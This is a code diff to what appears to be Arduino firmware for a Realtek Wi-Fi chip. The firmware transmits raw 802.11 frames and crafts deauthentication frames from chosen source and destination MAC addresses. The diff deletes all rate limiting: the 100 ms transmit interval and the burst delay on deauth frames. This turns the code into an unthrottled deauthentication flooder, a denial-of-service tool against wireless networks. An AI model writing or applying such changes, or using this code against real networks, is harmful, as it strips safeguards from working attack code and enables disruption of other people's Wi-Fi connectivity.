@@ -1,10 +1,6 @@
 #include "wifi_cust_tx.h"
 #include <Arduino.h>
 
-// Global counter to prevent overflows
-static uint32_t last_tx_time = 0;
-static const uint16_t MIN_TX_INTERVAL = 100; // ms
-
 /*
  * Transmits a raw 802.11 frame with a given length.
  * The frame must be valid and have a sequence number of 0 as it will be set automatically.
@@ -13,12 +9,6 @@ static const uint16_t MIN_TX_INTERVAL = 100; // ms
  * @param size The size of the frame
 */
 void wifi_tx_raw_frame(void* frame, size_t length) {
-    static uint32_t last_tx_time = 0;
-    uint32_t now = millis();
-    if (now - last_tx_time < 100) {
-        delay(100 - (now - last_tx_time));
-    }
-
     uint8_t *ptr = (uint8_t *)**(uint32_t **)(rltk_wlan_info + 0x10);
     uint8_t *frame_control = (uint8_t *)alloc_mgtxmitframe(ptr + 0xae0);
 
@@ -31,8 +21,6 @@ void wifi_tx_raw_frame(void* frame, size_t length) {
         *(uint32_t *)(frame_control + 0x18) = length;
         dump_mgntframe(ptr, frame_control);
     }
-    
-    last_tx_time = millis();
 }
 
 /*
@@ -50,14 +38,7 @@ void wifi_tx_deauth_frame(void* src_mac, void* dst_mac, uint16_t reason) {
   memcpy(&frame.access_point, src_mac, 6);
   memcpy(&frame.destination, dst_mac, 6);
   frame.reason = reason;
-  
-  // Limit deauth bursts
-  static uint8_t deauth_count = 0;
-  if(++deauth_count > 5) {
-    delay(500);
-    deauth_count = 0;
-  }
-  
+
   wifi_tx_raw_frame(&frame, sizeof(DeauthFrame));
 }
 
